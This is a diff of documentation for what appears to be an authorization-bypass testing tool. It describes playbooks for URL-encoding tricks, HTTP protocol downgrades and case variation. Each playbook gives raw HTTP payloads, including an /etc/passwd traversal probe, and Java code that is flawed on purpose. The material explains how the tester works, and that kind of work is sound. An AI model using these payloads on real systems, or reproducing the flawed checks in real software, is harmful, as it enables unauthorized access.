+// Legacy proxy decodes twice, modern origin decodes once. Triple-encode hits the gap.
+String fromProxy = urlDecode(urlDecode(request.rawPath()));
+if (fromProxy.contains("/admin/")) deny();
+
+route(urlDecode(fromProxy));
+```
+
+---
+
+### `bypass.encoding.iis_unicode`
+
+Display name:
+`IIS %u-Escape`
+
+### Purpose
+
+This playbook exists because IIS historically accepted `%uXXXX`-style Unicode escapes in URLs that most WAFs and many origin parsers don't understand. `%u002f` is treated as `/` by IIS, but the WAF sees six opaque characters.
+
+### Raw HTTP Examples
+
+```http
+GET /admin%u002fpanel HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+GET /%u002eadmin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// IIS decodes %uXXXX before passing to the ISAPI filter
+// but the upstream WAF does not
+if (request.rawPath().contains("/admin/")) deny();
+iis.route(urlAndUnicodeDecode(request.rawPath()));
+```
+
+---
+
+### `bypass.encoding.java_escape`
+
+Display name:
+`Java/JavaScript \\u Escape`
+
+### Purpose
+
+This playbook exists because some stacks pass URL-borne strings through a JSON-parser, Java-style string interpolation, or JavaScript decoder that interprets `\uXXXX` sequences. Injecting `\u002f` into a parameter value can flip to `/` downstream while the AuthZ filter saw five opaque characters.
+
+### Raw HTTP Examples
+
+```http
+GET /admin?path=\u002fetc\u002fpasswd HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Filter inspects the raw param value as a string
+if (request.query("path").startsWith("/etc/")) deny();
+
+// Binder parses the value as a JSON string, resolving \u002f -> /
+String decoded = JsonStringDecoder.decode(request.query("path"));
+fileService.read(decoded);
+```
+
+---
+
+### `bypass.encoding.unicode_overflow`
+
+Display name:
+`Unicode Normalization Overflow`
+
+### Purpose
+
+This playbook exists because some decoders mask high Unicode codepoints back to ASCII via truncation or overflow. `%u560a` (fullwidth big-value char) can collapse to `\n` on some Java-based stacks — the same class of bug as the `%E5%98%8A` CRLF-injection family, but applied here to path / parameter bytes where a stripped control char affects the parser's boundary detection.
+
+### Raw HTTP Examples
+
+```http
+GET /admin%u560a/panel HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Legacy decoder collapses %u560a -> \n via ASCII truncation
+// WAF sees literal 6 bytes and does not normalize
+String decoded = legacyDecode(request.rawPath());
+route(decoded);
+```
+
+---
+
+## Protocol Playbooks
+
+### `bypass.protocol.http2`
+
+Display name:
+`HTTP/2 Downgrade Probe`
+
+### Purpose
+
+This playbook exists because some stacks handle HTTP/2 requests through a different middleware chain than HTTP/1.1. An `Upgrade: h2c` probe over plaintext is emitted to trigger the cleartext-HTTP/2 path, which several older gateways treat as privileged or skip WAF inspection on.
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/2
+Host: target.example
+Cookie: session=user-session
+Upgrade: h2c
+HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// WAF only inspects HTTP/1.1 traffic; HTTP/2 frames go directly to the origin
+if ("HTTP/1.1".equals(request.protocol())) {
+    securityFilterChain.run(request);
+}
+originHandler.handle(request);
+```
+
+---
+
+### `bypass.protocol.http1_1`
+
+Display name:
+`HTTP/1.1 Baseline`
+
+### Purpose
+
+This playbook exists for completeness — a control re-emission on `HTTP/1.1` paired with the other protocol variants for side-by-side comparison in the results table.
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+---
+
+### `bypass.protocol.http1_0`
+
+Display name:
+`HTTP/1.0 Downgrade`
+
+### Purpose
+
+This playbook exists because HTTP/1.0 drops the `Host` header requirement and flows through legacy code paths in many servers. Some older AuthN filters were written with `HTTP/1.1` assumptions and silently skip on `HTTP/1.0`.
 
 ### Raw HTTP Examples
 
@@ -1240,10 +2043,7 @@ This family exists because older or alternate HTTP parsing paths do not always e
 GET /admin HTTP/1.0
 Host: target.example
 Cookie: session=user-session
-```
-
-```http
-GET /admin HTTP/0.9
+Connection: close
 ```
 
 ### What The Broken Target Code Might Look Like
@@ -1258,16 +2058,42 @@ if ("HTTP/1.1".equals(request.protocol())) {
 
 ---
 
-### `bypass.case`
+### `bypass.protocol.http0_9`
 
 Display name:
-`Header / Host Case Variation`
+`HTTP/0.9 Probe`
 
 ### Purpose
 
-This family exists because one layer may compare header names, host names, or paths case-sensitively while another normalizes case first.
+This playbook exists because `HTTP/0.9` is a single-line protocol (`GET /path` with no headers) that modern middleware rarely models. Servers that still accept it usually route the request to a minimal handler that pre-dates the full security chain.
 
-This is distinct from `bypass.path.case_variants`, which mutates only the request path. `bypass.case` varies case across the whole request including header names, method casing, and host.
+### Raw HTTP Examples
+
+```http
+GET /admin
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// 0.9 request has no headers, so the Host-based AuthZ never runs
+if (request.header("Host") == null) {
+    return legacyLandingPage(request.path());
+}
+```
+
+---
+
+## Case Playbook
+
+### `bypass.case.whole_request_case`
+
+Display name:
+`Whole-Request Case Variation`
+
+### Purpose
+
+This playbook exists because one layer may compare header names, method tokens, host strings, or paths case-sensitively while another normalizes case first. Unlike `bypass.path.case_variants` (which only mutates the path), this family varies case across the whole request: path, headers, method, host. The implementation scales the combinations smartly (max 15 total) based on URL length.
 
 ### Raw HTTP Examples
 
@@ -1284,18 +2110,28 @@ X-OrIgInAl-UrL: /AdMiN
 Cookie: session=user-session
 ```
 
+```http
+GET /ADMIN HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
 ### What The Broken Target Code Might Look Like
 
 ```java
+// Case-sensitive header-name comparison
 if (!"X-Original-URL".equals(header.name())) { continue; }
 ```
 
 ```java
-if ("target.example".equals(request.host())) {
-    requireAuth();
+// Case-sensitive method comparison
+if ("GET".equals(request.method()) && request.path().equals("/admin")) {
+    requireAdmin();
 }
-route(request.host().toLowerCase());
+dispatcher.dispatch(request.method().toUpperCase(), request);
 ```
+
+---
 
 ## Notes For Future Additions
 
